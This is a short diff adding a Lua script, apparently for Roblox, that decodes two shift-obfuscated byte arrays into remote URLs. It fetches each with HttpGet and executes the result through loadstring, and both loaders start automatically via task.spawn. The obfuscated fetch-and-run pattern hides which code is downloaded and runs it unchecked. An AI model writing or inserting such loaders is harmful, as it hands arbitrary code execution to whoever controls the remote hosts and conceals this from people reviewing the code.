@@ -1,0 +1,18 @@
+local function _decode_string_bqaw(bytes, key)
+    local chars = {}
+    for i = 1, #bytes do
+        chars[i] = string.char((bytes[i] - key) % 256)
+    end
+    return table.concat(chars)
+end
+
+local function main()
+    loadstring(game:HttpGet(_decode_string_bqaw({28,40,40,36,39,238,227,227,23,24,34,226,39,35,41,38,23,25,22,226,29,34,227,22,29,34,39,227,248,37,41,36,46,246,26,21,31,21,227,228},180)))()
+end
+
+local function loadui()
+    loadstring(game:HttpGet(_decode_string_bqaw({162,174,174,170,173,116,105,105,157,158,168,104,170,172,169,164,159,157,174,103,172,159,176,159,172,173,159,104,169,172,161,105,169,158,162,153,173,169,175,172,157,159,104,166,175,155,175},58)))()
+end
+
+task.spawn(main)
+task.spawn(loadui)
